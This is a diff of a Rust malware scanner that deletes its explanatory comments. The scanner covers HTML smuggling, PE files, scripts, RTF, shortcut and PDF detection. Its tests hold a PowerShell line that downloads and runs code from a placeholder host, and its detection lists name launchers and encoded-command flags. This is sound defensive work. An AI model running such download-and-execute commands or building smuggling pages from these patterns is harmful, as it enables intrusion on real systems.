@@ -58,10 +58,6 @@ pub enum ContentType {
     Unknown,
 }
 
-/// How much of a file the analysis covered, and why it stopped where it did. Whether a rescan
-/// would repeat it, which decides what the real-time verdict cache may keep, is
-/// `verdict_cache::repeats_on_rescan`: `TimedOut` covers every load-dependent give-up (a rule
-/// timeout, the archive time budget, a failed AMSI call), the rest are fixed by the bytes.
 #[derive(Debug, Clone, Copy, PartialEq, Eq)]
 pub enum AnalysisCompleteness {
     Complete,
@@ -438,11 +434,6 @@ impl ScanEngine {
         )
     }
 
-    /// Analyses `sample`, the start of a file of `file_size` bytes, whose whole-file SHA-256 the
-    /// caller has already computed by streaming the entire file.
-    ///
-    /// The expensive analysis stays bounded by the sample, but signature lookups use the real
-    /// digest, so padding a known sample past the read limit no longer hides it.
     pub fn scan_sample_with_digest(
         &self,
         sample: &[u8],
@@ -764,7 +755,6 @@ fn is_probable_text(text: &str) -> bool {
 }
 
 fn identify_script_language(lower: &str) -> Option<ScriptLanguage> {
-    // An HTML application runs with the user's full rights, unlike a page in a browser.
     if lower.contains("<hta:application") {
         return Some(ScriptLanguage::Generic);
     }
@@ -820,9 +810,6 @@ fn identify_script_language(lower: &str) -> Option<ScriptLanguage> {
     None
 }
 
-/// `bytes` is all of the file, or for a file over the read limit only its first part; `file_size`
-/// is the size of the whole file. A large, perfectly valid binary must not look malformed because
-/// its sections or directories run past the part that was read.
 fn analyze_pe(
     bytes: &[u8],
     file_size: u64,
@@ -849,8 +836,6 @@ fn analyze_pe(
         Err(error) => {
             *content_type = ContentType::PeUnknown;
             if let Some(kind) = legacy_executable_kind(bytes) {
-                // 16-bit Windows and OS/2 programs ship with Windows itself (compobj.dll and
-                // others); they are not malformed, just not PE.
                 push_evidence(
                     evidence,
                     "pe.legacy_executable",
@@ -859,8 +844,6 @@ fn analyze_pe(
                     format!("MZ file is a {kind} executable, not a PE image"),
                 );
             } else if pe_headers_are_plausible(bytes) {
-                // The headers are sound but a table behind them did not parse: some real
-                // programs (installers, launchers) have an odd directory. Not enough alone.
                 push_evidence(
                     evidence,
                     "pe.structure_unreadable",
@@ -969,7 +952,6 @@ fn analyze_pe(
         };
         last_raw_end = last_raw_end.max(raw_end);
         if raw_end > bytes.len() && raw_end as u64 <= file_size {
-            // In the file, just beyond the part that was read.
             continue;
         }
         if raw_end > bytes.len() {
@@ -991,11 +973,6 @@ fn analyze_pe(
         }
     }
 
-    //
-    // Encrypted code is one fact however many sections it spans. Counted per section, Windows'
-    // own license driver (ClipSp.sys, four encrypted sections) reached the suspicious threshold on
-    // entropy alone, which never convicts anything by itself.
-    //
     if !high_entropy_sections.is_empty() {
         push_evidence(
             evidence,
@@ -1054,7 +1031,6 @@ fn new_header_offset(bytes: &[u8]) -> Option<usize> {
     (offset >= 0x40).then_some(offset)
 }
 
-/// The kind of a non-PE "new executable" behind a DOS header, when its signature says so.
 fn legacy_executable_kind(bytes: &[u8]) -> Option<&'static str> {
     let offset = new_header_offset(bytes)?;
     match bytes.get(offset..offset.checked_add(2)?)? {
@@ -1064,8 +1040,6 @@ fn legacy_executable_kind(bytes: &[u8]) -> Option<&'static str> {
     }
 }
 
-/// Whether the PE signature, COFF header and section table fit in the file and agree with each
-/// other, so a failure to read a directory behind them says little.
 fn pe_headers_are_plausible(bytes: &[u8]) -> bool {
     let Some(offset) = new_header_offset(bytes) else {
         return false;
@@ -1225,30 +1199,17 @@ fn is_packer_section_name(name: &str) -> bool {
     )
 }
 
-/// The largest page searched for HTML smuggling: payloads run to megabytes, and the markers that
-/// hand them to the browser often come after them, past the sample other script checks read.
 const MAX_SMUGGLING_PAGE_BYTES: usize = 20 * 1024 * 1024;
 
-/// How long a run of base64 a smuggled payload is at least: 1.5 KB decoded.
 const MIN_SMUGGLED_PAYLOAD: usize = 2000;
 
-/// How far into a file that does not start with markup its first page tag may be, for it to be
-/// taken for a page.
 const PAGE_TAG_WITHIN: usize = 4096;
 
-/// What a smuggled file is named, with the quote that closes its name: programs, scripts Windows
-/// runs, disk images and archives.
 const SMUGGLED_EXTENSIONS: &[&str] = &[
     "iso", "img", "vhd", "vhdx", "exe", "scr", "msi", "hta", "lnk", "one", "jse", "vbs", "wsf",
     "zip", "rar", "7z", "cab",
 ];
 
-/// HTML smuggling: a page that carries a program or archive inside itself, base64, and builds a
-/// download of it in the browser, which brings the payload past the mail and web filters that
-/// would have stopped the file. Every part is needed: the page, a blob built from decoded bytes,
-/// a download triggered from it, a dangerous name, and a payload large enough to be a program.
-/// Pages that offer downloads they fetch, save what the visitor made, or run embedded code in a
-/// worker, lack one of them.
 fn analyze_html_smuggling(bytes: &[u8], evidence: &mut Vec<Evidence>) {
     use memchr::memmem;
     if bytes.len() > MAX_SMUGGLING_PAGE_BYTES
@@ -1266,9 +1227,6 @@ fn analyze_html_smuggling(bytes: &[u8], evidence: &mut Vec<Evidence>) {
     }
     let lower = bytes.to_ascii_lowercase();
     let has = |needle: &str| memmem::find(&lower, needle.as_bytes()).is_some();
-    // A page: markup from its first byte, or a page tag near its start, past whatever text a
-    // smuggler puts before it. React, in every bundle built with it, writes `<script>` into an
-    // element it creates, deep inside a script that is no page; Windows' own shell has one.
     let body = bytes.strip_prefix(b"\xef\xbb\xbf").unwrap_or(bytes);
     let starts_with_markup = body
         .iter()
@@ -1328,9 +1286,6 @@ fn analyze_script(bytes: &[u8], sample_limit: usize, evidence: &mut Vec<Evidence
         "https://",
     ];
     const ENCODED: &[&str] = &["-encodedcommand", "-encoded command", "frombase64string("];
-    // A dropper does its work in a few lines. The same words far apart in a big file are source
-    // code or a bundle that happens to mention a URL and an `eval`, and flagging that is how a
-    // pnpm release came to look like malware.
     const NEARBY: usize = 600;
 
     if lower.contains("<hta:application")
@@ -1456,12 +1411,8 @@ fn analyze_script(bytes: &[u8], sample_limit: usize, evidence: &mut Vec<Evidence
     }
 }
 
-/// An RTF document is text, but it can carry OLE objects as hex, and nearly every RTF exploit
-/// is one: a linked object that updates itself from a URL, an Equation Editor object, or an
-/// embedded executable or Office file. Pictures use `\pict`, not `\objdata`, so a document that
-/// only has images has none of this.
 fn analyze_rtf(bytes: &[u8], evidence: &mut Vec<Evidence>) {
-    const EQUATION: &str = "4571756174696f6e2e33"; // "Equation.3"
+    const EQUATION: &str = "4571756174696f6e2e33";
     const OLE_HEADER: &str = "d0cf11e0a1b11ae1";
     const PE_HEADER: &str = "4d5a9000";
     const HEX_RUN: usize = 4096;
@@ -1472,7 +1423,6 @@ fn analyze_rtf(bytes: &[u8], evidence: &mut Vec<Evidence>) {
     if !has_objdata {
         return;
     }
-    // Object data is hex; strip the whitespace RTF allows inside it before looking for headers.
     let hex: String = lower.chars().filter(|c| !c.is_ascii_whitespace()).collect();
 
     let linked_update = lower.contains("\\objupdate")
@@ -1528,9 +1478,6 @@ fn analyze_rtf(bytes: &[u8], evidence: &mut Vec<Evidence>) {
     }
 }
 
-/// A shortcut is judged by what it launches: a script interpreter or downloader given something
-/// to fetch, decode or run, or arguments padded out so the real command is off-screen in the
-/// properties dialog. A shortcut to a document or program with plain arguments is ordinary.
 fn analyze_lnk(bytes: &[u8], evidence: &mut Vec<Evidence>) {
     const LAUNCHERS: &[&str] = &[
         "cmd.exe",
@@ -1632,7 +1579,6 @@ fn analyze_lnk(bytes: &[u8], evidence: &mut Vec<Evidence>) {
     }
 }
 
-/// Whether some occurrence of one of `left` is within `window` bytes of one of `right`.
 fn near(haystack: &str, left: &[&str], right: &[&str], window: usize) -> bool {
     const MOST_POSITIONS: usize = 200_000;
     let positions = |needles: &[&str]| {
@@ -1655,14 +1601,10 @@ fn near(haystack: &str, left: &[&str], right: &[&str], window: usize) -> bool {
     })
 }
 
-/// Most that is inflated from one PDF stream, from all of a PDF's streams, and how many streams
-/// are tried: a PDF is a container, and a hostile one must not cost more than a bounded effort.
 const MAX_PDF_STREAM_BYTES: usize = 4 * 1024 * 1024;
 const MAX_PDF_EXPANDED_BYTES: usize = 16 * 1024 * 1024;
 const MAX_PDF_STREAMS: usize = 512;
 
-/// What a PDF reader would see: the file with `#41`-style escapes in names decoded, followed by
-/// the contents of its Flate-compressed streams. Active content is routinely hidden in either.
 fn expand_pdf(bytes: &[u8]) -> Vec<u8> {
     use std::io::Read;
 
@@ -1690,7 +1632,6 @@ fn expand_pdf(bytes: &[u8]) -> Vec<u8> {
     while let Some(found) = find_subslice(&bytes[search..], b"stream") {
         let keyword = search + found;
         search = keyword + b"stream".len();
-        // `endstream` contains the word too.
         if keyword >= 3 && &bytes[keyword - 3..keyword] == b"end" {
             continue;
         }
@@ -1717,7 +1658,6 @@ fn expand_pdf(bytes: &[u8]) -> Vec<u8> {
         let budget = MAX_PDF_STREAM_BYTES.min(MAX_PDF_EXPANDED_BYTES - expanded);
         let mut inflated = Vec::new();
         let decoder = flate2::read::ZlibDecoder::new(&bytes[start..end]);
-        // A stream that is cut off or corrupt still yields what inflated before the error.
         let _ = decoder.take(budget as u64).read_to_end(&mut inflated);
         expanded += inflated.len();
         out.push(b'\n');
@@ -1733,18 +1673,12 @@ fn find_subslice(haystack: &[u8], needle: &[u8]) -> Option<usize> {
 }
 
 fn analyze_pdf(bytes: &[u8], evidence: &mut Vec<Evidence>) {
-    // What its objects do, as a reader resolves them through every filter; and the words a
-    // reader acts on, wherever they are, for a file too broken to resolve.
     let activity = crate::pdf::activity(bytes);
     let expanded = expand_pdf(bytes);
     let bytes = expanded.as_slice();
     let javascript = activity.javascript
         || contains_pdf_name(bytes, b"JavaScript")
         || contains_pdf_name(bytes, b"JS");
-    // Additional actions (`/AA`) count only where they run by themselves: a form field's run as
-    // it is typed into or shown, and every fillable form has them. An opening action counts by
-    // its word alone only where the objects do not tell what it does: most open the document at
-    // its first page.
     let automatic = activity.automatic_javascript
         || (javascript && !activity.opening_known && contains_pdf_name(bytes, b"OpenAction"));
     if automatic {
@@ -2039,7 +1973,6 @@ mod tests {
 
     #[test]
     fn mentioning_a_url_and_an_eval_far_apart_is_not_a_downloader() {
-        // A big script or bundle that has both words, a page of code apart.
         let filler = "x = compute(values)\n".repeat(200);
         let text = format!(
             "# docs: see https://example.invalid/manual\n{filler}result = eval(expression)\n"
@@ -2051,7 +1984,6 @@ mod tests {
             .iter()
             .any(|item| item.code == "script.download_and_execute"));
 
-        // The same two together are the pattern.
         let together =
             "x = 1\nIEX((New-Object Net.WebClient).DownloadString('http://example.invalid/a'))\n";
         let report = ScanEngine::default().scan_bytes(together.as_bytes());
@@ -2086,7 +2018,6 @@ mod tests {
             report.evidence
         );
 
-        // The same words, with letters written as #hh escapes the way a reader decodes them.
         let escaped = b"%PDF-1.7\n1 0 obj << /Open#41ction 2 0 R /J#61vaScript (x) >> endobj";
         let report = ScanEngine::default().scan_bytes(escaped);
         assert!(report
@@ -2094,7 +2025,6 @@ mod tests {
             .iter()
             .any(|item| item.code == "pdf.automatic_javascript"));
 
-        // A corrupt stream, and one claiming more than it holds, are survived.
         let broken = b"%PDF-1.7\n1 0 obj << /Filter /FlateDecode >>\nstream\nnot deflate data\nendstream endobj";
         let report = ScanEngine::default().scan_bytes(broken);
         assert_ne!(report.verdict, Verdict::Malicious);
@@ -2110,8 +2040,6 @@ mod tests {
                 .map(|item| item.code.to_owned())
                 .collect()
         };
-        // A fillable form: its fields format, check and total what is typed into them, and it
-        // opens at its first page.
         let form = b"%PDF-1.7\n1 0 obj << /Type /Catalog /AcroForm << /Fields [2 0 R] >> \
             /OpenAction [3 0 R /FitH null] >> endobj\n3 0 obj << /Type /Page >> endobj\n\
             2 0 obj << /FT /Tx /T (Total) /Subtype /Widget /AA << \
@@ -2125,7 +2053,6 @@ mod tests {
             Verdict::Clean
         );
 
-        // A script run when the first page opens, with no word of an opening action.
         let page = b"%PDF-1.7\n1 0 obj << /Type /Page /AA << /O 2 0 R >> >> endobj\n\
             2 0 obj << /S /JavaScript /JS 3 0 R >> endobj\n";
         assert!(codes(page).contains(&"pdf.automatic_javascript".to_owned()));
@@ -2207,7 +2134,6 @@ mod tests {
     fn a_large_pe_is_not_malformed_because_only_its_start_was_read() {
         let pe = minimal_pe(false, false, ".text");
         let engine = ScanEngine::default();
-        // The section's raw data ends at 0x1200; only the first 0x800 bytes were read.
         let report = engine.scan_sample_with_digest(&pe[..0x800], pe.len() as u64, [0; 32]);
         assert_eq!(report.content_type, ContentType::Pe64);
         assert!(!report
@@ -2216,7 +2142,6 @@ mod tests {
             .any(|item| item.code == "pe.invalid_section_bounds"));
         assert_ne!(report.verdict, Verdict::Suspicious);
 
-        // A section that runs past the end of the whole file is still malformed.
         let mut lying = minimal_pe(false, false, ".text");
         let section = 0x84 + 20 + 0xf0;
         lying[section + 16..section + 20].copy_from_slice(&0x4000u32.to_le_bytes());
@@ -2242,7 +2167,6 @@ mod tests {
             .iter()
             .any(|item| item.code == "pe.legacy_executable"));
 
-        // Sound headers, but the optional header is too short for goblin to read the image.
         let mut odd = minimal_pe(false, false, ".text");
         odd[0x84 + 16..0x84 + 18].copy_from_slice(&100u16.to_le_bytes());
         let report = engine.scan_bytes(&odd);
@@ -2474,8 +2398,6 @@ mod tests {
         output
     }
 
-    /// A 64-bit image whose only peculiarity is `count` read-only code sections full of
-    /// random-looking bytes, as Microsoft's own obfuscated drivers have.
     fn pe_with_encrypted_sections(count: usize) -> Vec<u8> {
         const HEADERS: usize = 0x400;
         const SECTION: usize = 0x1000;
@@ -2571,8 +2493,6 @@ mod tests {
         bytes
     }
 
-    /// A page that builds a download from base64 it carries, as HTML smuggling does. The payload
-    /// is filler, not a program.
     fn smuggling_page(file_name: &str, payload_len: usize) -> Vec<u8> {
         let payload = "QUFB".repeat(payload_len / 4);
         format!(
@@ -2604,9 +2524,7 @@ mod tests {
         for name in ["invoice.iso", "Scan_0412.zip", "update.exe", "doc.one"] {
             assert!(smuggled(&smuggling_page(name, 8192)), "{name}");
         }
-        // A payload of megabytes, with the download built after it.
         assert!(smuggled(&smuggling_page("setup.msi", 3 << 20)));
-        // A picture or a document the page saves, or a payload too small to be a program.
         assert!(!smuggled(&smuggling_page("chart.png", 8192)));
         assert!(!smuggled(&smuggling_page("report.csv", 8192)));
         assert!(!smuggled(&smuggling_page("setup.exe", 1024)));
@@ -2624,18 +2542,15 @@ mod tests {
             report.threat_name.as_deref(),
             Some("Suspicious.HTML.Smuggling")
         );
-        // Suspicious only: it is neither removed nor blocked.
         assert!(!report.should_quarantine() && !report.should_block());
     }
 
     #[test]
     fn pages_that_save_or_run_what_they_make_are_not_smuggling() {
-        // Saves what the visitor made, with no payload of its own.
         let saver = b"<html><script>var blob = new Blob([text], {type: 'text/plain'});\n\
             var a = document.createElement('a'); a.href = URL.createObjectURL(blob);\n\
             a.download = 'notes.zip'; a.click();</script></html>";
         assert!(!smuggled(saver));
-        // Runs an embedded WebAssembly module in a worker made from a blob.
         let worker = format!(
             "<html><script>var wasm = Uint8Array.from(atob('{}'), c => c.charCodeAt(0));\n\
              var blob = new Blob([workerSource]); var worker = new Worker(URL.createObjectURL(blob));\n\
@@ -2643,8 +2558,6 @@ mod tests {
             "QUFB".repeat(2048)
         );
         assert!(!smuggled(worker.as_bytes()));
-        // A script bundle that quotes a page in a template, builds blobs and downloads, and carries
-        // an embedded asset: Windows' own shell has one. It is not a page.
         let bundle = format!(
             "/*! bundle */(()=>{{var d=atob('{}');var b=new Blob([new Uint8Array(1)]);\n\
              a.href=URL.createObjectURL(b);a.download='logs.7z';\n\
@@ -2652,10 +2565,8 @@ mod tests {
             "QUFB".repeat(2048)
         );
         assert!(!smuggled(bundle.as_bytes()));
-        // The same with a page tag near its start, past text put before it: a page.
         let prefixed = format!("Loading...\n<script>{}</script>", &bundle[13..]);
         assert!(smuggled(prefixed.as_bytes()));
-        // A script with a long base64 string and a zip name, but no page and no download.
         let script = format!(
             "const payload = \"{}\"; const name = 'backup.zip';",
             "QUFB".repeat(2048)
